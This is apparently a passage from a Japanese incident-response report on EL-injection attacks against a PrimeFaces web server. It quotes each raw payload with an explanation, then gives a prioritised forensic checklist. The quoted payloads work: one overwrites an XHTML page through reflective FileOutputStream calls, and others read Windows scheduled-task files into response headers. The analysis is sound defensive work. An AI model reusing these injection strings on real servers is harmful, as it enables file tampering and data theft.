+  ${P=facesContext.externalContext.request.servletContext.getRealPath('/').concat('xhtml/common/windowOpen.xhtml');f=''.getClass().forName('java.io.FileOutputStream').getConstructor(''.getClass()).newInstance(P);f.write(''.getClass().forName('java.util.Base64').getMethod('getDecoder').invoke(null).decode('PD94bWwgdmVyc2lvbj0iMS4wIiBlbmNvZGluZz0iVVRGLTgiID8+CjwhRE9DVFlQRSBodG1sPgo8aHRtbCB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMTk5OS94aHRtbCI+Cjxib2R5PgpGNjM1MVBST0JFCiN7MSsyfQojeycnLmdldENsYXNzKCkuZm9yTmFtZSgnamF2YS5sYW5nLlN5c3RlbScpLmdldE1ldGhvZCgnZ2V0UHJvcGVydHknLCcnLmdldENsYXNzKCkpLmludm9rZShudWxsLCdqYXZhLnZlcnNpb24nKX0KPC9ib2R5Pgo8L2h0bWw+Cg=='));f.close();facesContext.externalContext.setResponseHeader('X-Pf-W','WROTE')}
+  解説:
+  既存の xhtml/common/windowOpen.xhtml を上書きする試行。埋め込み内容は識別文字列 F6351PROBE、EL算術評価、Javaバージョン取得を含む検証用ページ。既存画面の破壊・改ざんの可能性。
+
+084行目 / 応答ヘッダー: X-Vrf-652f2449
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-Vrf-652f2449','e3272c7b879d')}
+  解説:
+  固定値 e3272c7b879d を応答ヘッダーに設定する評価確認試行。
+
+085行目 / 応答ヘッダー: X-PF
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-PF', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null, ((''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance(('C:/Windows/System32/Tasks/' + ''.getClass().forName('java.net.URLDecoder').getMethod('decode',''.getClass(),''.getClass()).invoke(null,'%E5%A4%96%E9%83%A8%E3%82%B5%E3%82%A4%E3%83%88%E6%AD%BB%E6%B4%BB%E7%9B%A3%E8%A6%96%28JIS%26T_API%29','UTF-8'))).exists() ? 'YES' : 'NO')), 'UTF-8'))}
+  解説:
+  Windowsタスク「外部サイト死活監視(JIS&T_API)」の定義ファイルの存在確認。
+
+086行目 / 応答ヘッダー: X-PF
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-PF', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null, ((''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.File'),''.getClass()).newInstance('C:/Windows/System32/Tasks/SyncTime','UTF-16').useDelimiter('\\A').next()).substring(0,Math.min((''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.File'),''.getClass()).newInstance('C:/Windows/System32/Tasks/SyncTime','UTF-16').useDelimiter('\\A').next()).length(),850))), 'UTF-8'))}
+  解説:
+  Windowsタスク SyncTime の定義をUTF-16で読み取り、先頭最大850文字を取得。
+
+087行目 / 応答ヘッダー: X-PF
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-PF', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null, ((''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('C:/Windows/System32/Tasks/SyncTime').exists() ? 'YES' : 'NO')), 'UTF-8'))}
+  解説:
+  SyncTime の定義ファイルの存在確認。
+
+088行目 / 応答ヘッダー: X-PF
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-PF', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null, ((''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream'),''.getClass()).newInstance(''.getClass().forName('java.io.FileInputStream').getConstructor(''.getClass()).newInstance('C:/Windows/System32/Tasks/SyncTime'),'UTF-16').useDelimiter('\\A').next().substring(0,Math.min((''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream'),''.getClass()).newInstance(''.getClass().forName('java.io.FileInputStream').getConstructor(''.getClass()).newInstance('C:/Windows/System32/Tasks/SyncTime'),'UTF-16').useDelimiter('\\A').next()).length(),800)))), 'UTF-8'))}
+  解説:
+  SyncTime の定義をUTF-16で読み取り、先頭最大800文字を取得する別の試行。
+
+089行目 / 応答ヘッダー: X-PF
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-PF', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null, ((''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.File')).newInstance('C:/Windows/System32/Tasks/'.concat(''.getClass().forName('java.net.URLDecoder').getMethod('decode',''.getClass(),''.getClass()).invoke(null,'%E5%A4%96%E9%83%A8%E3%82%B5%E3%82%A4%E3%83%88%E6%AD%BB%E6%B4%BB%E7%9B%A3%E8%A6%96%28JIS%26T_API%29','UTF-8'))).useDelimiter('\\A').next()).substring(0,Math.min((''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.File')).newInstance('C:/Windows/System32/Tasks/'.concat(''.getClass().forName('java.net.URLDecoder').getMethod('decode',''.getClass(),''.getClass()).invoke(null,'%E5%A4%96%E9%83%A8%E3%82%B5%E3%82%A4%E3%83%88%E6%AD%BB%E6%B4%BB%E7%9B%A3%E8%A6%96%28JIS%26T_API%29','UTF-8'))).useDelimiter('\\A').next()).length(),700))), 'UTF-8'))}
+  解説:
+  Windowsタスク「外部サイト死活監視(JIS&T_API)」の定義の先頭最大700文字を取得。タスク作成・変更ではない。
+
+■ 優先調査
+1. 28～30、42、45、53行: p.jsp の作成・変更。展開先、バックアップ、EDR、NTFS MFT/USN、JSPコンパイルログを保全・確認。
+2. 55、58行: 内部実行。アクセスログに直接の p.jsp がなくても否定不可。Java子プロセスと o.txt の証跡を突合。
+3. 83行: windowOpen.xhtml の改ざん。信頼できる配布物とのハッシュ比較、更新時刻、アクセス・JSFログを確認。
+4. 49、51行: 削除試行。現在ファイルがなくても過去の存在を否定できない。
+5. 設定・DB・タスク定義の読み取り: 応答ヘッダーを保存したWAF等のログ、DB監査、機密情報の露出範囲を確認。タスクの変更有無は別途監査。
+6. 2号機との差異: 1号機にはXHTML上書き、Windowsタスク定義探索、結果ファイル生成用JSPの書き込みが含まれる。両機の成功可否は個別に確認する。
+7. 証拠保全後、隔離、脆弱なPrimeFacesの更新、露出した可能性のある資格情報のローテーションを検討。
+※ 攻撃コードの再実行やWebShellの再構成は実施していない。
